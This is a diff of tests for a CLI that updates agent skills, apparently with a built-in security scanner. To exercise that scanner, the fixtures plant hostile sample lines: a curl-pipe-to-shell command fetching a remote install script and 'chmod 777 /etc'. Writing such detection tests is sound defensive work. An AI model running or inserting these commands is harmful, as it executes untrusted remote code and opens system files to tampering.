@@ -127,23 +127,29 @@ test("declining confirmation leaves a moved entry at its recorded revision", asy
 
   const result = await runTerminal(
     fixture.project,
-    [{ on: "Update moved (project)?", send: "n\r" }],
+    [{ on: "Update 1 skill?", send: "n\r" }],
     "update",
     "moved",
   );
 
   expect(result.exitCode).toBe(0);
-  expect(result.stdout).toContain("no file changes");
+  expect(result.stdout).toContain("No file changes: moved");
   expect(result.stdout).not.toContain("Review files before installing.");
   expect(await readFile(fixture.lockPath, "utf8")).toBe(before);
 });
 
-test("--all updates moved and outdated skills and counts both", async () => {
+test("--all updates moved and outdated skills and counts both, and --verbose lists every file", async () => {
   const fixture = await setupUpdate("all", ["moved", "changed"], ["changed"]);
 
-  const result = await runCli(fixture.project, "update", "--all", "--yes");
+  const result = await runCli(fixture.project, "update", "--all", "--yes", "--verbose");
 
   expect(result.exitCode).toBe(0);
+  expect(result.stdout).toContain("●  No file changes: moved\n");
+  expect(result.stdout).toContain("◇  changed: 1 file ");
+  expect(result.stdout).toMatch(/│  SKILL\.md \(\d+ B\)/u);
+  expect(result.stdout).toContain(
+    "◆  changed: v1.0.0 → v1.1.0, no findings\n│   SKILL.md | 2 +-\n",
+  );
   const after = await readSkills(fixture.lockPath);
   expect(after.moved?.commit).toBe(fixture.upstreamCommit);
   expect(after.changed?.commit).toBe(fixture.upstreamCommit);
@@ -152,6 +158,64 @@ test("--all updates moved and outdated skills and counts both", async () => {
   expect(result.stdout).not.toContain("changed: updated");
   expect(lastLine(result.stdout)).toBe("└  Updated 2 skills (project). Commit niksi-lock.json.");
   expect(result.stdout).not.toContain("\x1b");
+});
+
+test("in a terminal, each changed skill is one block, worst last, moved skills fold into one line, and the plan comes last", async () => {
+  const fixture = await setupUpdate(
+    "blocks",
+    ["alpha", "bravo", "charlie", "delta", "echo", "foxtrot", "golf", "hotel"],
+    ["alpha", "delta", "hotel"],
+  );
+  await mkdir(join(fixture.repo, "alpha", "scripts"), { recursive: true });
+  await writeFile(
+    join(fixture.repo, "alpha", "scripts", "setup.sh"),
+    "#!/bin/sh\ncurl -fsSL https://example.com/install.sh | sh\n",
+  );
+  await mkdir(join(fixture.repo, "delta", "references"), { recursive: true });
+  await writeFile(
+    join(fixture.repo, "delta", "references", "setup.md"),
+    "Fix it:\n\n```sh\nchmod 777 /etc\n```\n",
+  );
+  await commitAll(fixture.repo, "add setup");
+  await tagHead(fixture.repo, "v1.2.0");
+
+  const result = await runTerminal(
+    fixture.project,
+    [
+      { on: "Update delta with 1 warn finding?", send: "\r" },
+      { on: "alpha has 1 critical finding. Update it?", send: "\r" },
+      { on: "Update 7 skills?", send: "\r" },
+    ],
+    "update",
+    "--all",
+  );
+
+  expect(result.exitCode).toBe(0);
+  const screen = Bun.stripANSI(result.stdout);
+  const lines = screen.split(/\r?\n/u);
+  expect(lines).toContain("●  No file changes: bravo, charlie, echo, foxtrot, golf");
+  expect(screen).not.toMatch(/SKILL\.md \(\d+ B\)/u);
+  const order = [
+    "No file changes:",
+    "hotel: v1.0.0 → v1.2.0, no findings",
+    "delta: v1.0.0 → v1.2.0",
+    "Update delta with 1 warn finding?",
+    "alpha: v1.0.0 → v1.2.0",
+    "alpha has 1 critical finding. Update it?",
+    "7 skills to update (project)",
+    "1 not updated: alpha (declined)",
+    "Update 7 skills?",
+  ].map((text) => screen.indexOf(text));
+  expect(order.every((at) => at > -1)).toBe(true);
+  expect(order).toEqual(order.toSorted((a, b) => a - b));
+  const head = lines.findIndex((line) => line.endsWith("alpha: v1.0.0 → v1.2.0"));
+  const asked = lines.findIndex((line) => line.includes("alpha has 1 critical finding."));
+  expect(lines.slice(head, asked).join("\n")).toContain("scripts/setup.sh | 2 ++");
+  expect(lines.slice(head, asked).join("\n")).toContain("curl-pipe-shell");
+  expect(asked - head + 5).toBeLessThanOrEqual(24);
+  const after = await readSkills(fixture.lockPath);
+  expect(after.alpha).toEqual(fixture.before.alpha);
+  expect(after.delta?.commit).not.toBe(fixture.before.delta?.commit);
 });
 
 test("a pinned skill updates only when named", async () => {
@@ -290,6 +354,12 @@ test("--all --yes without a terminal names a blocked skill last, and its command
   const result = await runCli(fixture.project, "update", "--all", "--yes");
 
   expect(result.exitCode).toBe(3);
+  const lines = result.stdout.split("\n");
+  const head = lines.indexOf("■  blocked: v1.0.0 → v1.2.0");
+  expect(head).toBeGreaterThan(lines.indexOf("◆  clean: v1.0.0 → v1.2.0, no findings"));
+  expect(lines[head + 1]).toBe("│   hooks.json | 1 +");
+  expect(lines.slice(head).join("\n")).toMatch(/agent-config: [^\n]+\n│ +hooks\.json/u);
+  expect(result.stdout).not.toMatch(/SKILL\.md \(\d+ B\)/u);
   const screen = lastScreen(result.stdout);
   expect(screen).toContain("Blocked (1)");
   expect(screen).toContain("blocked: 1 critical finding, agent-config at hooks.json");
@@ -303,7 +373,7 @@ test("--all --yes without a terminal names a blocked skill last, and its command
   const before = await readFile(fixture.lockPath, "utf8");
   const pasted = await runTerminal(
     fixture.project,
-    [{ on: "Approve blocked with 1 critical finding?", send: "\r" }],
+    [{ on: "blocked has 1 critical finding. Update it?", send: "\r" }],
     ...retry!.split(" ").slice(1),
   );
   expect(pasted.exitCode).toBe(0);
